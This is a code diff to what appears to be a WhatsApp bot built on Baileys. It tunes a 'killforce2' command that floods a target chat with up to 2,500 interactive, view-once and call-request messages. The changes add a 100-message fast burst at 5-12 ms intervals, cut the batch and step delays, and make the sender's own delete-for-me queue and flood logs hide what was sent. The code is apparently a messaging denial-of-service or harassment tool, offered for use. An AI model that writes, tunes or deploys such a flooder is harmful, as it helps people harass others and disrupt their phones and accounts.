@@ -785,6 +785,10 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         batchDelayMaxMs = 0,
         stepDelayMs = 250,
         stepDelayMaxMs = 0,
+        fastBurstCount = 0,
+        burstStepDelayMs = 0,
+        burstStepDelayMaxMs = 0,
+        relayTimeoutMs = 4500,
         batchProductInsert = false,
         defaultDeliveryMode = 'viewonce'
     } = options;
@@ -903,8 +907,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const trackedFloodIds = [];
     const deleteQueue = (!skipDeleteForMe && typeof sock?.chatModify === 'function')
-        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 2600 })
+        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 250, maxQueue: 2600 })
         : null;
+    if (deleteQueue && count > 10) {
+        deleteQueue.pause();
+    }
     let sentCount = 0;
     let failCount = 0;
     let consecutiveFails = 0;
@@ -914,7 +921,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         if (!isSocketOpen(sock)) {
             throw new Error('Socket connection closed');
         }
-        await waitForSocketBackpressure(sock, 256 * 1024);
+        await waitForSocketBackpressure(sock, 512 * 1024);
 
         const richMessage = generateWAMessageFromContent(targetJid, envelope.msgToRelay, {
             userJid: normalizedUserJid,
@@ -937,7 +944,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
         await Promise.race([
             sock.relayMessage(targetJid, richMessage.message, relayOpts),
-            new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
+            new Promise((_, rej) => setTimeout(() => rej(new Error(`Relay timeout (${Math.round(relayTimeoutMs / 1000)}s)`)), relayTimeoutMs))
         ]);
 
         if (deleteQueue && richMessage?.key?.id) {
@@ -964,7 +971,12 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         ? buildPureCallRequestInteractive()
         : null;
 
-    const getStepPause = () => {
+    const getStepPause = (index) => {
+        if (fastBurstCount > 0 && index < fastBurstCount) {
+            return burstStepDelayMaxMs > burstStepDelayMs
+                ? randomBetween(burstStepDelayMs, burstStepDelayMaxMs)
+                : burstStepDelayMs;
+        }
         if (stepDelayMaxMs > stepDelayMs) {
             return randomBetween(stepDelayMs, stepDelayMaxMs);
         }
@@ -1016,11 +1028,10 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             }
 
             if (i + 1 < count) {
-                if ((i + 1) % 15 === 0) {
-                    await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 220, 300);
-                }
+                const inFastBurst = fastBurstCount > 0 && (i + 1) <= fastBurstCount;
                 if (deliveryMode === 'ultra' && !hadError && (i + 1) % 5 === 0 && ultraCallInteractive) {
-                    await sleep(getStepPause());
+                    const callPause = getStepPause(i);
+                    if (callPause > 0) await sleep(callPause);
                     try {
                         await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
                     } catch (emojiErr) {
@@ -1029,13 +1040,16 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                 }
                 const isBatchBoundary = batchSize > 0 && (i + 1) % batchSize === 0;
                 if (isBatchBoundary) {
+                    purgeTrackedFloodLogs(trackedFloodIds);
+                    if (deleteQueue) deleteQueue.resume();
+
                     const totalBatchDelay = batchDelayMs > 0
                         ? (batchDelayMaxMs > batchDelayMs ? randomBetween(batchDelayMs, batchDelayMaxMs) : batchDelayMs)
                         : 0;
                     const preRatio = 0.45 + Math.random() * 0.25;
                     if (totalBatchDelay > 0) {
                         const preDelay = (batchProductInsert && deliveryMode === 'ultra' && !hadError)
-                            ? Math.max(Math.round(totalBatchDelay * preRatio), 300)
+                            ? Math.max(Math.round(totalBatchDelay * preRatio), 200)
                             : totalBatchDelay;
                         await sleep(preDelay);
                     }
@@ -1046,7 +1060,8 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             } catch (saqibErr) {
                                 console.error(`[${label}] Batch mr saqib call insert at ${i + 1}/${count} failed:`, saqibErr?.message || saqibErr);
                             }
-                            await sleep(getStepPause());
+                            const midPause = getStepPause(i);
+                            if (midPause > 0) await sleep(midPause);
                         }
                         if (ultraOrderInteractive) {
                             try {
@@ -1060,18 +1075,21 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             await sleep(postDelay);
                         }
                     }
-                    if (typeof global.gc === 'function') {
-                        try { global.gc(); } catch (_) {}
-                    }
+                    await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 300, 390, false);
+                    if (deleteQueue) deleteQueue.pause();
                 } else {
-                    const pauseMs = hadError ? Math.max(stepDelayMs, 1500) : getStepPause();
-                    await sleep(pauseMs);
+                    if (!inFastBurst && (i + 1) % 50 === 0) {
+                        await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 300, 390, false);
+                    }
+                    const pauseMs = hadError ? Math.max(stepDelayMs, 150) : getStepPause(i);
+                    if (pauseMs > 0) await sleep(pauseMs);
                 }
             }
         }
 
         if (deleteQueue) {
-            await deleteQueue.flushShort(1500);
+            deleteQueue.resume();
+            await deleteQueue.flushShort(2000);
         }
         purgeTrackedFloodLogs(trackedFloodIds);
 
@@ -1113,11 +1131,15 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         reactEmoji: '⚡',
         defaultCount: 2000,
         maxCount: 2500,
+        fastBurstCount: 100,
+        burstStepDelayMs: 5,
+        burstStepDelayMaxMs: 12,
         batchSize: 100,
-        batchDelayMs: 1800,
-        batchDelayMaxMs: 4200,
-        stepDelayMs: 25,
-        stepDelayMaxMs: 40,
+        batchDelayMs: 650,
+        batchDelayMaxMs: 1200,
+        stepDelayMs: 12,
+        stepDelayMaxMs: 25,
+        relayTimeoutMs: 4500,
         batchProductInsert: true,
         defaultDeliveryMode: 'ultra'
     });
